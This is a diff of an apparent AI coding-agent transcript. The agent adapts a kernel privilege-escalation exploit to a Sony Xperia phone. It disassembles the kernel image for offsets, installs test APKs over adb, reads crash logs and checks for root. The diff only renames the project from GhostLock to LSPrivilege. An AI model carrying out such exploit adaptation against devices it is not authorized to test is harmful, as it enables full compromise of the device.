-> - Ran `python3 -c 'from pathlib import Path; p=Path("/Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/boot.img").read_bytes(); n=int.from_bytes(p[8:12],"little"); h=int.from_bytes(p[20:24],"little"); s=(h+4095)&~4095; Path("/Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image").write_bytes(p[s:s+n]); print(hex(s),hex(n))'
-> /opt/homebrew/opt/llvm/bin/llvm-objdump -D -b binary -m aarch64 --start-address=0x299e70 --stop-address=0x29a400 /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image | sed -n '1,260p'`
+> - Ran `python3 -c 'from pathlib import Path; p=Path("/Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/boot.img").read_bytes(); n=int.from_bytes(p[8:12],"little"); h=int.from_bytes(p[20:24],"little"); s=(h+4095)&~4095; Path("/Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image").write_bytes(p[s:s+n]); print(hex(s),hex(n))'
+> /opt/homebrew/opt/llvm/bin/llvm-objdump -D -b binary -m aarch64 --start-address=0x299e70 --stop-address=0x29a400 /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image | sed -n '1,260p'`
 >
 > </details>
 >
@@ -507,14 +507,14 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 >
 > - Ran `/opt/homebrew/bin/brew install binutils`
 >
-> - Ran `/opt/homebrew/opt/binutils/bin/gobjdump -D -b binary -m aarch64 --start-address=0x299e70 --stop-address=0x29a400 /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image | sed -n '1,280p'`
+> - Ran `/opt/homebrew/opt/binutils/bin/gobjdump -D -b binary -m aarch64 --start-address=0x299e70 --stop-address=0x29a400 /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image | sed -n '1,280p'`
 >
-> - Ran `PATH=/opt/homebrew/opt/rustup/bin:/opt/homebrew/bin:$PATH cargo run --quiet --release --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/boot.img 0x1777034
-> /opt/homebrew/opt/binutils/bin/gobjdump -D -b binary -m aarch64 --start-address=0x57e34c --stop-address=0x57ec80 /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image | sed -n '1,340p'`
+> - Ran `PATH=/opt/homebrew/opt/rustup/bin:/opt/homebrew/bin:$PATH cargo run --quiet --release --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/boot.img 0x1777034
+> /opt/homebrew/opt/binutils/bin/gobjdump -D -b binary -m aarch64 --start-address=0x57e34c --stop-address=0x57ec80 /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image | sed -n '1,340p'`
 >
-> - Ran `/opt/homebrew/opt/binutils/bin/gobjdump -D -b binary -m aarch64 --start-address=0x57f928 --stop-address=0x57fa40 /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image`
+> - Ran `/opt/homebrew/opt/binutils/bin/gobjdump -D -b binary -m aarch64 --start-address=0x57f928 --stop-address=0x57fa40 /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image`
 >
-> - Ran `/opt/homebrew/opt/binutils/bin/gobjdump -D -b binary -m aarch64 --start-address=0x57fa30 --stop-address=0x57fb10 /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image`
+> - Ran `/opt/homebrew/opt/binutils/bin/gobjdump -D -b binary -m aarch64 --start-address=0x57fa30 --stop-address=0x57fb10 /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image`
 >
 > <details><summary>Explored 2 files</summary>
 >
@@ -525,7 +525,7 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 >
 > - Wrote `./tools/extract_rs/src/derive.rs` (+24 -0)
 >
-> - Ran `PATH=/opt/homebrew/opt/rustup/bin:/opt/homebrew/bin:$PATH cargo fmt --manifest-path tools/extract_rs/Cargo.toml && PATH=/opt/homebrew/opt/rustup/bin:/opt/homebrew/bin:$PATH cargo test --manifest-path tools/extract_rs/Cargo.toml && PATH=/opt/homebrew/opt/rustup/bin:/opt/homebrew/bin:$PATH cargo run --quiet --release --manifest-path tools/extract_rs/Cargo.toml -- /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/boot.img --format json --allow-missing --out /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/offsets-pselect.json`
+> - Ran `PATH=/opt/homebrew/opt/rustup/bin:/opt/homebrew/bin:$PATH cargo fmt --manifest-path tools/extract_rs/Cargo.toml && PATH=/opt/homebrew/opt/rustup/bin:/opt/homebrew/bin:$PATH cargo test --manifest-path tools/extract_rs/Cargo.toml && PATH=/opt/homebrew/opt/rustup/bin:/opt/homebrew/bin:$PATH cargo run --quiet --release --manifest-path tools/extract_rs/Cargo.toml -- /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/boot.img --format json --allow-missing --out /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/offsets-pselect.json`
 >
 > </details>
 >
@@ -540,17 +540,17 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 >
 > - Wrote `./src/core/util.c` (+0 -6)
 >
-> - Ran `find /private/tmp/ghostlock-research -maxdepth 2 -type d -print 2>/dev/null; rg -n "MCAST_BLOCK_SOURCE|sendmmsg|stamp|futex_wait_requeue_pi|TRIGGER" /private/tmp/ghostlock-research/adapt 2>/dev/null | sed -n '1,260p'`
+> - Ran `find /private/tmp/lsprivilege-research -maxdepth 2 -type d -print 2>/dev/null; rg -n "MCAST_BLOCK_SOURCE|sendmmsg|stamp|futex_wait_requeue_pi|TRIGGER" /private/tmp/lsprivilege-research/adapt 2>/dev/null | sed -n '1,260p'`
 >
 > <details><summary>Explored 6 files, a search</summary>
 >
 > - Searched for `waiter_thread|thread_Y|do_pselect_fake|do_tcp|tcp_route_selected|consumer` in `main.c`
 > - Read `./src/core/main.c`
 > - Read `./src/core/main.c`
-> - Read `/private/tmp/ghostlock-research/adapt/poc-mcast/docs/VERIFICATION.md`
-> - Read `/private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c`
-> - Read `/private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c`
-> - Read `/private/tmp/ghostlock-research/adapt/exploit-finale/src/stamp_mcast.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/poc-mcast/docs/VERIFICATION.md`
+> - Read `/private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/exploit-finale/src/stamp_mcast.c`
 >
 > </details>
 >
@@ -565,23 +565,23 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 >
 > <details><summary>Edited 3 files, explored 9 files, 4 searches, ran 5 commands</summary>
 >
-> - Ran `git status --short && cargo run --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image __arm64_sys_setsockopt __sys_setsockopt sock_common_setsockopt udp_setsockopt ip_setsockopt do_ip_setsockopt`
+> - Ran `git status --short && cargo run --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image __arm64_sys_setsockopt __sys_setsockopt sock_common_setsockopt udp_setsockopt ip_setsockopt do_ip_setsockopt`
 >
-> - Ran `for s in __arm64_sys_setsockopt __sys_setsockopt sock_common_setsockopt udp_setsockopt ip_setsockopt do_ip_setsockopt ip_mc_source; do cargo run --quiet --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image "$s" 2>/dev/null; done`
+> - Ran `for s in __arm64_sys_setsockopt __sys_setsockopt sock_common_setsockopt udp_setsockopt ip_setsockopt do_ip_setsockopt ip_mc_source; do cargo run --quiet --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image "$s" 2>/dev/null; done`
 >
-> - Ran `GOBJDUMP=$(brew --prefix binutils)/bin/gobjdump; IMG=/Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image; "$GOBJDUMP" -D -b binary -m aarch64 --adjust-vma=0 --start-address=0x124c4e0 --stop-address=0x124c720 "$IMG"; "$GOBJDUMP" -D -b binary -m aarch64 --adjust-vma=0 --start-address=0x125d500 --stop-address=0x125d650 "$IMG"; "$GOBJDUMP" -D -b binary -m aarch64 --adjust-vma=0 --start-address=0x145f640 --stop-address=0x145f760 "$IMG"; "$GOBJDUMP" -D -b binary -m aarch64 --adjust-vma=0 --start-address=0x140dcc0 --stop-address=0x140de00 "$IMG"`
+> - Ran `GOBJDUMP=$(brew --prefix binutils)/bin/gobjdump; IMG=/Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image; "$GOBJDUMP" -D -b binary -m aarch64 --adjust-vma=0 --start-address=0x124c4e0 --stop-address=0x124c720 "$IMG"; "$GOBJDUMP" -D -b binary -m aarch64 --adjust-vma=0 --start-address=0x125d500 --stop-address=0x125d650 "$IMG"; "$GOBJDUMP" -D -b binary -m aarch64 --adjust-vma=0 --start-address=0x145f640 --stop-address=0x145f760 "$IMG"; "$GOBJDUMP" -D -b binary -m aarch64 --adjust-vma=0 --start-address=0x140dcc0 --stop-address=0x140de00 "$IMG"`
 >
-> - Ran `GOBJDUMP=$(brew --prefix binutils)/bin/gobjdump; IMG=/Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image; "$GOBJDUMP" -D -b binary -m aarch64 --start-address=0x140dce4 --stop-address=0x140eaf8 "$IMG" > /private/tmp/ip_setsockopt.dis; rg -n -C 12 '#0x2b|#0x108|#264|140eaf8' /private/tmp/ip_setsockopt.dis`
+> - Ran `GOBJDUMP=$(brew --prefix binutils)/bin/gobjdump; IMG=/Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image; "$GOBJDUMP" -D -b binary -m aarch64 --start-address=0x140dce4 --stop-address=0x140eaf8 "$IMG" > /private/tmp/ip_setsockopt.dis; rg -n -C 12 '#0x2b|#0x108|#264|140eaf8' /private/tmp/ip_setsockopt.dis`
 >
 > <details><summary>Explored a file, 2 searches</summary>
 >
-> - Read `/private/tmp/ghostlock-research/adapt/poc-mcast/poc_mcastv2.c`
+> - Read `/private/tmp/lsprivilege-research/adapt/poc-mcast/poc_mcastv2.c`
 > - Searched for `WAITER_OFF|STAMP_OFF|mcast|MCAST_BLOCK_SOURCE` in `adapt`
 > - Searched for `do_tcp_fake_lock_route|do_pselect_fake_lock_route|waiter_thread` in `src`
 >
 > </details>
 >
-> - Ran `for s in __arm64_sys_futex do_futex futex_wait_requeue_pi rt_mutex_slowlock_block; do cargo run --quiet --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image "$s" 2>/dev/null; done; sed -n '45,115p' /private/tmp/ghostlock-research/adapt/exploit-finale/src/stamp_registry.c; sed -n '50,100p' /private/tmp/ghostlock-research/adapt/exploit-finale/src/stamp_mcast.c; sed -n '210,250p' src/core/main.c; sed -n '1,240p' src/core/fops.c`
+> - Ran `for s in __arm64_sys_futex do_futex futex_wait_requeue_pi rt_mutex_slowlock_block; do cargo run --quiet --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image "$s" 2>/dev/null; done; sed -n '45,115p' /private/tmp/lsprivilege-research/adapt/exploit-finale/src/stamp_registry.c; sed -n '50,100p' /private/tmp/lsprivilege-research/adapt/exploit-finale/src/stamp_mcast.c; sed -n '210,250p' src/core/main.c; sed -n '1,240p' src/core/fops.c`
 >
 > <details><summary>Explored 10 files, 2 searches</summary>
 >
@@ -610,14 +610,14 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 >
 > <details><summary>Ran 8 commands</summary>
 >
-> - Ran `./gradlew :app:assembleDebug && adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk' && adb -s QV770MFGJ1 shell pm list packages | rg ghostlock`
-> - Ran `rustup target add aarch64-linux-android && ./gradlew :app:assembleDebug && adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
+> - Ran `./gradlew :app:assembleDebug && adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk' && adb -s QV770MFGJ1 shell pm list packages | rg lsprivilege`
+> - Ran `rustup target add aarch64-linux-android && ./gradlew :app:assembleDebug && adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
 > - Ran `which cargo rustc rustup; cargo --version; rustc --version; rustup show; rg -n "cargo|RUST" build.gradle.kts Makefile`
-> - Ran `RUSTBIN=$(dirname "$(rustup which cargo)"); PATH="$RUSTBIN:$PATH" ./gradlew :app:assembleDebug && adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
-> - Ran `./gradlew --stop; RUSTBIN=$(dirname "$(rustup which cargo)"); PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache :app:assembleDebug && adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'`
-> - Ran `adb -s QV770MFGJ1 shell cmd package resolve-activity --brief com.yukonga.ghostlock; adb -s QV770MFGJ1 shell monkey -p com.yukonga.ghostlock -c android.intent.category.LAUNCHER 1; sleep 2; adb -s QV770MFGJ1 shell uiautomator dump /sdcard/window.xml >/dev/null; adb -s QV770MFGJ1 shell cat /sdcard/window.xml`
-> - Ran `adb -s QV770MFGJ1 shell pm list packages | rg -i 'ghost|yukong|lock'; aapt=$(find "$HOME/Library/Android/sdk/build-tools" -name aapt | sort | tail -1); "$aapt" dump badging 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk' | head -5`
-> - Ran `adb -s QV770MFGJ1 shell input keyevent 82; adb -s QV770MFGJ1 shell input swipe 550 2200 550 400 300; sleep 1; adb -s QV770MFGJ1 shell cmd package resolve-activity --brief com.ghostlock.app; adb -s QV770MFGJ1 shell monkey -p com.ghostlock.app -c android.intent.category.LAUNCHER 1; sleep 2; adb -s QV770MFGJ1 shell uiautomator dump /sdcard/window.xml >/dev/null; adb -s QV770MFGJ1 shell cat /sdcard/window.xml | tr '>' '>\n' | rg 'text=|content-desc=' | tail -30`
+> - Ran `RUSTBIN=$(dirname "$(rustup which cargo)"); PATH="$RUSTBIN:$PATH" ./gradlew :app:assembleDebug && adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
+> - Ran `./gradlew --stop; RUSTBIN=$(dirname "$(rustup which cargo)"); PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache :app:assembleDebug && adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'`
+> - Ran `adb -s QV770MFGJ1 shell cmd package resolve-activity --brief com.yukonga.lsprivilege; adb -s QV770MFGJ1 shell monkey -p com.yukonga.lsprivilege -c android.intent.category.LAUNCHER 1; sleep 2; adb -s QV770MFGJ1 shell uiautomator dump /sdcard/window.xml >/dev/null; adb -s QV770MFGJ1 shell cat /sdcard/window.xml`
+> - Ran `adb -s QV770MFGJ1 shell pm list packages | rg -i 'ghost|yukong|lock'; aapt=$(find "$HOME/Library/Android/sdk/build-tools" -name aapt | sort | tail -1); "$aapt" dump badging 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk' | head -5`
+> - Ran `adb -s QV770MFGJ1 shell input keyevent 82; adb -s QV770MFGJ1 shell input swipe 550 2200 550 400 300; sleep 1; adb -s QV770MFGJ1 shell cmd package resolve-activity --brief org.lsposed.lsprivilege; adb -s QV770MFGJ1 shell monkey -p org.lsposed.lsprivilege -c android.intent.category.LAUNCHER 1; sleep 2; adb -s QV770MFGJ1 shell uiautomator dump /sdcard/window.xml >/dev/null; adb -s QV770MFGJ1 shell cat /sdcard/window.xml | tr '>' '>\n' | rg 'text=|content-desc=' | tail -30`
 >
 > </details>
 </details>
@@ -627,7 +627,7 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 请解锁手机并点击一次 **Run**；预计会再次黑屏重启。完成后告诉我，我会自动提取 last_kmsg 并计算 Xperia 的精确覆盖偏移。
 
 > 已执行并重启
-> [@README.md](file:///Users/nickji/Documents/Program/Analysis/ghostlock-app/README.md)
+> [@README.md](file:///Users/nickji/Documents/Program/Analysis/lsprivilege-app/README.md)
 
 <details><summary>4 previous messages</summary>
 
@@ -638,7 +638,7 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 > - Ran `adb wait-for-device; adb -s QV770MFGJ1 shell getprop sys.boot.reason; adb -s QV770MFGJ1 shell dumpsys dropbox --print SYSTEM_LAST_KMSG > /private/tmp/a301so-mcast-probe-last-kmsg.txt; rg -n -i -C 5 'Unable to handle|virtual address|Internal error|pc :|lr :|x2[0-9]|x1[0-9]|Call trace|Kernel panic|rt_mutex' /private/tmp/a301so-mcast-probe-last-kmsg.txt | head -160`
 > - Ran `python3 - <<'PY'
 > from pathlib import Path
-> p=Path('/Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image').read_bytes()
+> p=Path('/Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image').read_bytes()
 > needle=bytes.fromhex('9b1f40f908c1bfb808050011481300b968c3bfb8')
 > start=0
 > while True:
@@ -647,10 +647,10 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 >  print(hex(i), 'fault', hex(i+16))
 >  start=i+1
 > PY
-> cargo run --quiet --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image 0x0 2>/dev/null || true`
+> cargo run --quiet --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image 0x0 2>/dev/null || true`
 > - Ran `python3 - <<'PY'
 > from pathlib import Path
-> for fn in ['/Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image','/Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/boot.img']:
+> for fn in ['/Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image','/Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/boot.img']:
 >  p=Path(fn).read_bytes()
 >  for hs in ['9b1f40f908c1bfb808050011481300b968c3bfb8','9b1f40f908c1bfb808050011481300b9']:
 >   n=bytes.fromhex(hs); print(fn, hs, hex(p.find(n)))
@@ -658,7 +658,7 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 > rg -n -C 15 'f9401f9b|b8bfc368' /private/tmp/*.dis || true`
 > - Ran `python3 - <<'PY'
 > from pathlib import Path
-> p=Path('/Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image').read_bytes()
+> p=Path('/Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image').read_bytes()
 > for h in ['68c3bfb8','481300b9','08050011','08c1bfb8','9b1f40f9']:
 >  n=bytes.fromhex(h); xs=[]; s=0
 >  while len(xs)<20:
@@ -667,8 +667,8 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 >   xs.append(hex(i));s=i+1
 >  print(h, xs)
 > PY`
-> - Ran `GOBJDUMP=$(brew --prefix binutils)/bin/gobjdump; IMG=/Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image; "$GOBJDUMP" -D -b binary -m aarch64 --start-address=0x1777a70 --stop-address=0x1777b00 "$IMG"; for x in c727c c75dc d07dc da1c4 177e64 177e7c; do "$GOBJDUMP" -D -b binary -m aarch64 --start-address=0x$x --stop-address=$((0x$x+4)) "$IMG"; done`
-> - Ran `cargo run --quiet --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image 0x1777ab4 2>/dev/null; cargo run --quiet --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_GhostLock_Analysis/a301so/67.2.A.3.178/kernel.Image 0x1777aa4 2>/dev/null`
+> - Ran `GOBJDUMP=$(brew --prefix binutils)/bin/gobjdump; IMG=/Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image; "$GOBJDUMP" -D -b binary -m aarch64 --start-address=0x1777a70 --stop-address=0x1777b00 "$IMG"; for x in c727c c75dc d07dc da1c4 177e64 177e7c; do "$GOBJDUMP" -D -b binary -m aarch64 --start-address=0x$x --stop-address=$((0x$x+4)) "$IMG"; done`
+> - Ran `cargo run --quiet --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image 0x1777ab4 2>/dev/null; cargo run --quiet --manifest-path tools/extract_rs/Cargo.toml --example lookup_offset -- /Users/nickji/Downloads/A301SO_LSPrivilege_Analysis/a301so/67.2.A.3.178/kernel.Image 0x1777aa4 2>/dev/null`
 >
 > </details>
 >
@@ -681,7 +681,7 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 > <details><summary>Edited a file, ran a command</summary>
 >
 > - Wrote `./src/core/fops.c` (+18 -11)
-> - Ran `./gradlew --stop >/dev/null; RUSTBIN=$(dirname "$(rustup which cargo)"); PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache :app:assembleDebug >/private/tmp/a301so-build.log && adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'; tail -20 /private/tmp/a301so-build.log`
+> - Ran `./gradlew --stop >/dev/null; RUSTBIN=$(dirname "$(rustup which cargo)"); PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache :app:assembleDebug >/private/tmp/a301so-build.log && adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'; tail -20 /private/tmp/a301so-build.log`
 >
 > </details>
 </details>
@@ -707,7 +707,7 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 >
 > <details><summary>Explored 2 searches</summary>
 >
-> - Searched for `ghostlock|fake_lock|fake_task|page_base|kernel page|slide|kernelsnitch|mcast|T20924` in `a301so-mcast-real-last-kmsg.txt`
+> - Searched for `lsprivilege|fake_lock|fake_task|page_base|kernel page|slide|kernelsnitch|mcast|T20924` in `a301so-mcast-real-last-kmsg.txt`
 > - Searched for `fake_lock =|page_base =|P0_KERNEL|kernel_phys_load|P0_PAGE` in `core`
 >
 > </details>
@@ -719,11 +719,11 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 > - Read `./src/core/util.c`
 > - Searched for `#define pr_|void pr_|pr_info` in `common.h`
 > - Read `./src/core/common.h`
-> - Searched for `native|ghostlock` in `main`
+> - Searched for `native|lsprivilege` in `main`
 >
 > </details>
 >
-> - Ran `adb -s QV770MFGJ1 shell run-as com.ghostlock.app cat files/.ghostlock_native.log > /private/tmp/a301so-mcast-real-native.log; tail -120 /private/tmp/a301so-mcast-real-native.log`
+> - Ran `adb -s QV770MFGJ1 shell run-as org.lsposed.lsprivilege cat files/.lsprivilege_native.log > /private/tmp/a301so-mcast-real-native.log; tail -120 /private/tmp/a301so-mcast-real-native.log`
 >
 > <details><summary>Explored a file, 2 searches</summary>
 >
@@ -733,9 +733,9 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 >
 > </details>
 >
-> - Ran `rg -n "set_unbuffer|g_home_dir|chdir" src/core -g '*.c'; adb shell run-as com.ghostlock.app find . -name '*ghostlock*native*' -o -name '*.log' -ls 2>/dev/null; adb shell run-as com.ghostlock.app ls -l files/.ghostlock_native.log`
+> - Ran `rg -n "set_unbuffer|g_home_dir|chdir" src/core -g '*.c'; adb shell run-as org.lsposed.lsprivilege find . -name '*lsprivilege*native*' -o -name '*.log' -ls 2>/dev/null; adb shell run-as org.lsposed.lsprivilege ls -l files/.lsprivilege_native.log`
 >
-> - Ran `adb shell run-as com.ghostlock.app sh -c 'od -An -tx1 -v files/.ghostlock_native.log | head; strings files/.ghostlock_native.log | tail -80'; sed -n '210,270p' app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt; rg -n "void set_unbuffer|set_unbuffer" src/core src -g '*.[ch]'`
+> - Ran `adb shell run-as org.lsposed.lsprivilege sh -c 'od -An -tx1 -v files/.lsprivilege_native.log | head; strings files/.lsprivilege_native.log | tail -80'; sed -n '210,270p' app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt; rg -n "void set_unbuffer|set_unbuffer" src/core src -g '*.[ch]'`
 >
 > </details>
 >
@@ -758,7 +758,7 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 >
 > - Ran `adb shell 'cat /proc/iomem | head -40; cat /sys/devices/system/memory/block_size_bytes; ls -d /sys/devices/system/memory/memory* | tail; for f in /sys/devices/system/memory/memory*/state; do [ "$(cat $f 2>/dev/null)" = online ] && basename $(dirname $f); done | head -5; for f in /sys/devices/system/memory/memory*/state; do [ "$(cat $f 2>/dev/null)" = online ] && basename $(dirname $f); done | tail -5'`
 >
-> - Ran `sed -n '500,560p' app/src/main/kotlin/com/ghostlock/app/data/AndroidGhostlockRepository.kt; sed -n '160,175p' src/core/kernelsnitch/utils.h; rg -n "KSNITCH_COLLISIONS" README* src`
+> - Ran `sed -n '500,560p' app/src/main/kotlin/org/lsposed/lsprivilege/data/AndroidLSPrivilegeRepository.kt; sed -n '160,175p' src/core/kernelsnitch/utils.h; rg -n "KSNITCH_COLLISIONS" README* src`
 >
 > <details><summary>Explored 2 files</summary>
 >
@@ -773,7 +773,7 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 >
 > - Ran `adb shell 'ls -l /proc/device-tree/memory*/reg /sys/firmware/devicetree/base/memory*/reg 2>/dev/null; for f in /proc/device-tree/memory*/reg /sys/firmware/devicetree/base/memory*/reg; do cat "$f" 2>/dev/null; done' | xxd -g8 | head -30`
 >
-> - Ran `./gradlew --stop >/dev/null; RUSTBIN=$(dirname "$(rustup which cargo)"); PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache :app:assembleDebug >/private/tmp/a301so-build-8coll.log && adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/GhostLock-v1.1(90)-arm64-v8a-debug.apk'; tail -12 /private/tmp/a301so-build-8coll.log`
+> - Ran `./gradlew --stop >/dev/null; RUSTBIN=$(dirname "$(rustup which cargo)"); PATH="$RUSTBIN:$PATH" ./gradlew --no-configuration-cache :app:assembleDebug >/private/tmp/a301so-build-8coll.log && adb -s QV770MFGJ1 install -r 'app/build/outputs/apk/debug/LSPrivilege-v1.1(90)-arm64-v8a-debug.apk'; tail -12 /private/tmp/a301so-build-8coll.log`
 >
 > </details>
 </details>
@@ -790,7 +790,7 @@ A301SO 的 `5.15.189` 低于上游首次修复版本 `5.15.212`，所以从版�
 >
 > <details><summary>Ran a command</summary>
 >
-> - Ran `adb -s QV770MFGJ1 shell 'id; getenforce; getprop sys.boot.reason; ps -A | grep -Ei "ksud|kernelsu|ghostlock" || true'; adb -s QV770MFGJ1 shell run-as com.ghostlock.app cat files/.ghostlock_native.log > /private/tmp/a301so-success-native.log; adb -s QV770MFGJ1 shell run-as com.ghostlock.app cat files/.ghostlock_ksu.log > /private/tmp/a301so-success-ksu.log 2>/dev/null || true; python3 - <<'PY'
